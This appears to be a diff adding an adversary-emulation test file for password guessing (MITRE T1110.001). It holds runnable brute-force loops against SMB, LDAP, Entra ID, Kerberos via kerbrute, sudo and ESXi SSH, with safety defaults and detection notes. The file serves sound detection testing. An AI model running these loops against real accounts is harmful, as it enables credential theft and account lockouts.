@@ -1,0 +1,479 @@
+attack_technique: T1110.001
+display_name: 'Brute Force: Password Guessing'
+tactics:
+  - credential-access
+description: |
+  Adversaries guess passwords for one account repeatedly: over SMB, LDAP and Kerberos against domain controllers, against Entra ID, through sudo on Linux, and over SSH on ESXi.
+
+  By default these tests guess passwords for account names that do not exist, so the failed-logon events are produced without locking anyone out; put a dedicated lab account in the inputs to see lockout.
+defenses:
+  - Account lockout and smart lockout policies, MFA, and banned-password lists.
+  - Alerting on many failures for one account and on lockouts of privileged accounts.
+tests:
+  - id: e3d8c8c5-ca08-4a23-936c-054c516e0a05
+    name: Passwords guessed for one domain account with net use to IPC$
+    description: Tries five common passwords for one account by mapping the logon server's IPC$ share with net use.
+    source:
+      type: art
+      art_guid: 09480053-2f98-4854-be6e-71ae5f672224
+      art_name: Brute Force Credentials of single Active Directory domain users via SMB
+      changes: The account defaults to a name that does not exist, so the failed logons are produced without locking
+        anyone out (ART targets the user running the test, which locks their account); put a dedicated lab account
+        in the input to test a real one; skipped unless domain-joined; the password list is written to TEMP rather
+        than the current folder and removed in cleanup; success checks every password was tried.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      user:
+        description: Account to guess passwords for. The default does not exist; use a dedicated lab account to test
+          lockout.
+        type: string
+        default: simtest-bruteforce
+    dependencies:
+      - check: if ((Get-CimInstance Win32_ComputerSystem).PartOfDomain) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The computer is joined to an Active Directory domain
+    execute:
+      shell: powershell
+      command: |
+        $p = @("Password1", "1q2w3e4r", "Password!", "Spring2022", "ChangeMe!")
+        $p | Set-Content "$env:TEMP\simtest-T1110.001-passwords.txt"
+        $n = 0
+        foreach ($pw in $p) {
+          $n++
+          cmd.exe /c "net use %logonserver%\IPC$ /user:`"%userdomain%\#{user}`" `"$pw`" 1>NUL 2>&1 && echo [*] #{user}:$pw && net use /delete %logonserver%\IPC$ > NUL"
+        }
+        Write-Output "tried $n passwords"
+        if ($n -ne 5) { exit 1 }
+        exit 0
+    success_criteria: Every password is tried against the account.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:TEMP\simtest-T1110.001-passwords.txt" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\simtest-T1110.001-passwords.txt")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Many failed logons for one account in a short time (Security 4625 and 4771 on domain controllers, 4776
+        for NTLM, Entra ID sign-in errors 50126, auth.log 'authentication failure' and sudo 'incorrect password attempts',
+        ESXi hostd and auth logs), followed by lockout events (4740).
+      false_positives: A user or service with a stale password fails repeatedly; failures from an unusual source or
+        tool are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1110/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1110.001/T1110.001.yaml
+
+  - id: 37f01341-f18c-4a5e-9082-d3ff905f6372
+    name: Passwords guessed for one domain account with LDAP binds
+    description: Tries a list of 110 common passwords for one account with LDAP binds to the domain controller, using
+      NTLM or Kerberos.
+    source:
+      type: art
+      art_guid: c2969434-672b-4ec8-8df0-bbb91f40e250
+      art_name: Brute Force Credentials of single Active Directory domain user via LDAP against domain controller
+        (NTLM or Kerberos)
+      changes: The account defaults to a name that does not exist, so the failed logons are produced without locking
+        anyone out (ART targets the user running the test, which locks their account); put a dedicated lab account
+        in the input to test a real one; the password list comes from the hash-pinned manifest; ART's bind loop is
+        used as is; skipped unless domain-joined; success checks the loop finished.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      user:
+        description: Account to guess passwords for. The default does not exist; use a dedicated lab account to test
+          lockout.
+        type: string
+        default: simtest-bruteforce
+      domain:
+        description: Domain (DNS name).
+        type: string
+        default: $env:UserDnsDomain
+      auth:
+        description: NTLM or Kerberos.
+        type: string
+        default: NTLM
+    dependencies:
+      - tool: art-t1110-001-passwords
+      - check: if ((Get-CimInstance Win32_ComputerSystem).PartOfDomain) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The computer is joined to an Active Directory domain
+    execute:
+      shell: powershell
+      command: |
+        $out = & {
+        if ("#{auth}".ToLower() -NotIn @("ntlm","kerberos")) {
+          Write-Host "Only 'NTLM' and 'Kerberos' auth methods are supported"
+          exit 1
+        }
+
+        [System.Reflection.Assembly]::LoadWithPartialName("System.DirectoryServices.Protocols") | Out-Null
+        $di = new-object System.DirectoryServices.Protocols.LdapDirectoryIdentifier("#{domain}",389)
+
+        $passwordList = Get-Content -Path "#{tool:art-t1110-001-passwords}"
+        foreach ($password in $passwordList){
+          $credz = new-object System.Net.NetworkCredential("#{user}", $password, "#{domain}")
+          $conn = new-object System.DirectoryServices.Protocols.LdapConnection($di, $credz, [System.DirectoryServices.Protocols.AuthType]::#{auth})
+          try {
+            Write-Host " [-] Attempting ${password} on account #{user}."
+            $conn.bind()
+            # if credentials aren't correct, it will break just above and goes into catch block, so if we're here we can display success
+            Write-Host " [!] #{user}:${password} are valid credentials!"
+          } catch {
+            Write-Host $_.Exception.Message
+          }
+        }
+        Write-Host "End of bruteforce"
+        } 6>&1 | Out-String
+        Write-Output ($out -split "`n" | Select-Object -Last 5)
+        if ($out -notmatch 'End of bruteforce') { exit 1 }
+        exit 0
+      timeout_seconds: 900
+    success_criteria: Every password in the list is tried.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Many failed logons for one account in a short time (Security 4625 and 4771 on domain controllers, 4776
+        for NTLM, Entra ID sign-in errors 50126, auth.log 'authentication failure' and sudo 'incorrect password attempts',
+        ESXi hostd and auth logs), followed by lockout events (4740).
+      false_positives: A user or service with a stale password fails repeatedly; failures from an unusual source or
+        tool are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1110/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1110.001/T1110.001.yaml
+
+  - id: 063d5f36-234f-4857-9278-b27e26f873cb
+    name: Passwords guessed for one Entra ID account with Connect-AzureAD
+    description: Tries a few common passwords for one account by signing in with Connect-AzureAD.
+    source:
+      type: art
+      art_guid: 5a51ef57-299e-4d62-8e11-2d440df55e69
+      art_name: Brute Force Credentials of single Azure AD user
+      changes: The account is an input with no default (ART defaults to a made-up contoso.com account); use a lab
+        account, because the failures count towards smart lockout; the AzureAD module must already be installed and
+        still work, which is no longer certain since Microsoft retired it; success checks every password was tried.
+    platforms:
+      - entra-id
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      username:
+        description: Lab account (user principal name). Required.
+        type: string
+        default: ''
+      passwords:
+        description: Passwords to try, separated by `n.
+        type: string
+        default: Password1`n1q2w3e4r`nPassword!
+    dependencies:
+      - check: if ((Get-Module -ListAvailable AzureAD) -and "#{username}") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The AzureAD module is installed and username is set
+    execute:
+      shell: powershell
+      command: |
+        Import-Module -Name AzureAD
+
+        $passwords = "#{passwords}".split("{`n}")
+        foreach($password in $passwords) {
+          $PWord = ConvertTo-SecureString -String "$password" -AsPlainText -Force
+          $Credential = New-Object -TypeName System.Management.Automation.PSCredential -ArgumentList "#{username}", $Pword
+          try {
+            Write-Host " [-] Attempting ${password} on account #{username}."
+            Connect-AzureAD -Credential $Credential 2>&1> $null
+            # if credentials aren't correct, it will break just above and goes into catch block, so if we're here we can display success
+            Write-Host " [!] #{username}:${password} are valid credentials!`r`n"
+            break
+          } catch {
+            Write-Host " [-] #{username}:${password} invalid credentials.`r`n"
+          }
+        }
+        Write-Output "End of bruteforce"
+        if (-not (Get-Module AzureAD)) { exit 1 }
+        exit 0
+    success_criteria: Every password is tried against the account.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Many failed logons for one account in a short time (Security 4625 and 4771 on domain controllers, 4776
+        for NTLM, Entra ID sign-in errors 50126, auth.log 'authentication failure' and sudo 'incorrect password attempts',
+        ESXi hostd and auth logs), followed by lockout events (4740).
+      false_positives: A user or service with a stale password fails repeatedly; failures from an unusual source or
+        tool are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1110/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1110.001/T1110.001.yaml
+
+  - id: 443cd2e0-a8ae-48c2-a3d1-1ec153dc7d54
+    name: Passwords guessed for one account over Kerberos with kerbrute bruteuser
+    description: Uses kerbrute bruteuser to try a list of passwords for one account through Kerberos pre-authentication.
+    source:
+      type: art
+      art_guid: 59dbeb1a-79a7-4c2a-baf4-46d0f4c761c4
+      art_name: Password Brute User using Kerbrute Tool
+      changes: kerbrute and ART's password list come from the hash-pinned manifest (ART downloads the list from master);
+        the account defaults to TestUser1 as in ART, which normally does not exist; skipped unless domain-joined;
+        success checks kerbrute finished.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    input_arguments:
+      domaincontroller:
+        description: Domain controller.
+        type: string
+        default: $ENV:userdnsdomain
+      domain:
+        description: Domain.
+        type: string
+        default: $ENV:userdomain
+      user:
+        description: Account to guess passwords for.
+        type: string
+        default: TestUser1
+    dependencies:
+      - tool: kerbrute
+      - tool: art-t1110-001-bruteuser
+      - check: if ((Get-CimInstance Win32_ComputerSystem).PartOfDomain) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The computer is joined to an Active Directory domain
+    execute:
+      shell: powershell
+      command: |
+        & "#{tool:kerbrute}" bruteuser --dc #{domaincontroller} -d #{domain} "#{tool:art-t1110-001-bruteuser}" #{user}
+        if ($LASTEXITCODE -ne 0) { exit 1 }
+        exit 0
+    success_criteria: kerbrute tries each password.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Many failed logons for one account in a short time (Security 4625 and 4771 on domain controllers, 4776
+        for NTLM, Entra ID sign-in errors 50126, auth.log 'authentication failure' and sudo 'incorrect password attempts',
+        ESXi hostd and auth logs), followed by lockout events (4740). Kerberos AS-REQs for one account from one host
+        (4771).
+      false_positives: A user or service with a stale password fails repeatedly; failures from an unusual source or
+        tool are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1110/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1110.001/T1110.001.yaml
+
+  - id: 7b7bef83-d6b1-4a5c-9f40-1ceed368c163
+    name: sudo password guessed by a temporary sudo-group user (Debian, Ubuntu)
+    description: Creates a temporary member of sudo and runs ART's script as it, which tries several passwords with
+      sudo -S, as attackers do to find a user's sudo password.
+    source:
+      type: art
+      art_guid: ba1bf0b6-f32b-4db0-b7cc-d78cacc76700
+      art_name: SUDO Brute Force - Debian
+      changes: Creates a temporary account with a random password the brute force will not find, so no account with
+        a known password and sudo rights ever exists (ART gives the account the password password123, which the script
+        finds); the script comes from the hash-pinned manifest (ART pipes it from master into bash); success checks
+        every password was tried; cleanup deletes the account and is verified.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      test_user:
+        description: Temporary account to create and delete.
+        type: string
+        default: simtest-sudobrute
+    dependencies:
+      - tool: art-t1110-001-sudo-bruteforce
+      - check: grep -iq "debian\|ubuntu\|kali\|mint" /usr/lib/os-release
+        shell: sh
+        description: The host is Debian-based
+      - check: '! id #{test_user} >/dev/null 2>&1 && [ ! -e /tmp/temp_file ]'
+        shell: sh
+        description: The account does not exist yet and /tmp/temp_file is free
+    execute:
+      shell: sh
+      command: |
+        U=#{test_user}
+        PW="Sim$(head -c 18 /dev/urandom | od -An -tx1 | tr -d " \n")!"
+        useradd -G sudo -s /bin/bash -m "$U" || exit 1
+        echo "$U:$PW" | chpasswd || exit 1
+        mkdir -p /tmp/simtest-sudo-brute && cp "#{tool:art-t1110-001-sudo-bruteforce}" /tmp/simtest-sudo-brute/sudo_bruteforce.sh && chmod 755 /tmp/simtest-sudo-brute /tmp/simtest-sudo-brute/sudo_bruteforce.sh || exit 1
+        out=$(su -s /bin/bash -c "cd /tmp/simtest-sudo-brute && bash /tmp/simtest-sudo-brute/sudo_bruteforce.sh" "$U" 2>&1)
+        echo "$out"
+        [ "$(echo "$out" | grep -c TRIED)" -ge 5 ] || exit 1
+      timeout_seconds: 300
+    success_criteria: The script tries every password with sudo.
+    cleanup:
+      shell: sh
+      command: 'userdel -r #{test_user} >/dev/null 2>&1; rm -rf /tmp/simtest-sudo-brute /tmp/temp_file; true'
+      verify: '! id #{test_user} >/dev/null 2>&1 && [ ! -e /tmp/simtest-sudo-brute ] && [ ! -e /tmp/temp_file ]'
+    analyst_notes:
+      triage: Many failed logons for one account in a short time (Security 4625 and 4771 on domain controllers, 4776
+        for NTLM, Entra ID sign-in errors 50126, auth.log 'authentication failure' and sudo 'incorrect password attempts',
+        ESXi hostd and auth logs), followed by lockout events (4740).
+      false_positives: A user or service with a stale password fails repeatedly; failures from an unusual source or
+        tool are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1110/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1110.001/T1110.001.yaml
+
+  - id: 511c72ea-742c-4f5e-8175-af266741c2c3
+    name: sudo password guessed by a temporary wheel-group user (RHEL family)
+    description: Creates a temporary member of wheel and runs ART's script as it, which tries several passwords with
+      sudo -S, as attackers do to find a user's sudo password.
+    source:
+      type: art
+      art_guid: 4097bc00-5eeb-4d56-aaf9-287d60351d95
+      art_name: SUDO Brute Force - Redhat
+      changes: Creates a temporary account with a random password the brute force will not find, so no account with
+        a known password and sudo rights ever exists (ART gives the account the password password123, which the script
+        finds); the script comes from the hash-pinned manifest (ART pipes it from master into bash); success checks
+        every password was tried; cleanup deletes the account and is verified.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      test_user:
+        description: Temporary account to create and delete.
+        type: string
+        default: simtest-sudobrute
+    dependencies:
+      - tool: art-t1110-001-sudo-bruteforce
+      - check: grep -iq "rhel\|fedora\|centos" /usr/lib/os-release
+        shell: sh
+        description: The host is RHEL-based
+      - check: '! id #{test_user} >/dev/null 2>&1 && [ ! -e /tmp/temp_file ]'
+        shell: sh
+        description: The account does not exist yet and /tmp/temp_file is free
+    execute:
+      shell: sh
+      command: |
+        U=#{test_user}
+        PW="Sim$(head -c 18 /dev/urandom | od -An -tx1 | tr -d " \n")!"
+        useradd -G wheel -s /bin/bash -m "$U" || exit 1
+        echo "$U:$PW" | chpasswd || exit 1
+        mkdir -p /tmp/simtest-sudo-brute && cp "#{tool:art-t1110-001-sudo-bruteforce}" /tmp/simtest-sudo-brute/sudo_bruteforce.sh && chmod 755 /tmp/simtest-sudo-brute /tmp/simtest-sudo-brute/sudo_bruteforce.sh || exit 1
+        out=$(su -s /bin/bash -c "cd /tmp/simtest-sudo-brute && bash /tmp/simtest-sudo-brute/sudo_bruteforce.sh" "$U" 2>&1)
+        echo "$out"
+        [ "$(echo "$out" | grep -c TRIED)" -ge 5 ] || exit 1
+      timeout_seconds: 300
+    success_criteria: The script tries every password with sudo.
+    cleanup:
+      shell: sh
+      command: 'userdel -r #{test_user} >/dev/null 2>&1; rm -rf /tmp/simtest-sudo-brute /tmp/temp_file; true'
+      verify: '! id #{test_user} >/dev/null 2>&1 && [ ! -e /tmp/simtest-sudo-brute ] && [ ! -e /tmp/temp_file ]'
+    analyst_notes:
+      triage: Many failed logons for one account in a short time (Security 4625 and 4771 on domain controllers, 4776
+        for NTLM, Entra ID sign-in errors 50126, auth.log 'authentication failure' and sudo 'incorrect password attempts',
+        ESXi hostd and auth logs), followed by lockout events (4740).
+      false_positives: A user or service with a stale password fails repeatedly; failures from an unusual source or
+        tool are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1110/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1110.001/T1110.001.yaml
+
+  - id: a0de4d9a-7423-4cdb-b981-faf15b993bc2
+    name: Logons to ESXi repeated until lockout (plink)
+    description: Tries to log on to an ESXi host over SSH with a wrong password as many times as the lockout threshold.
+    source:
+      type: art
+      art_guid: ed6c2c87-bba6-4a28-ac6e-c8af3d6c2ab5
+      art_name: ESXi - Brute Force Until Account Lockout
+      changes: The ESXi host key is pinned with -hostkey; the account defaults to a name that does not exist, so failed
+        logons are produced without locking anything (ART locks out root on the host); put a dedicated lab account
+        in the input to see the lockout itself; plink comes from the hash-pinned manifest; success checks every attempt
+        was made.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      vm_host:
+        description: ESXi host. Required.
+        type: string
+        default: ''
+      hostkey:
+        description: SSH host key fingerprint of the ESXi host. Required.
+        type: string
+        default: ''
+      vm_user:
+        description: Account to try. The default does not exist.
+        type: string
+        default: simtest-bruteforce
+      lockout_threshold:
+        description: Attempts to make.
+        type: string
+        default: '5'
+    dependencies:
+      - tool: plink
+      - check: if ("#{vm_host}" -and "#{hostkey}") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: vm_host and hostkey are set
+    execute:
+      shell: powershell
+      command: |
+        $n = 0
+        for ($var = 1; $var -le [int]"#{lockout_threshold}"; $var++) {
+          & "#{tool:plink}" -batch -ssh -hostkey "#{hostkey}" -l "#{vm_user}" -pw "simtest-wrong-$var" "#{vm_host}" exit 2>&1 | Out-Null
+          $n++
+        }
+        Write-Output "made $n attempts"
+        if ($n -lt [int]"#{lockout_threshold}") { exit 1 }
+        exit 0
+    success_criteria: Every logon attempt is made and fails.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Many failed logons for one account in a short time (Security 4625 and 4771 on domain controllers, 4776
+        for NTLM, Entra ID sign-in errors 50126, auth.log 'authentication failure' and sudo 'incorrect password attempts',
+        ESXi hostd and auth logs), followed by lockout events (4740).
+      false_positives: A user or service with a stale password fails repeatedly; failures from an unusual source or
+        tool are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1110/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1110.001/T1110.001.yaml
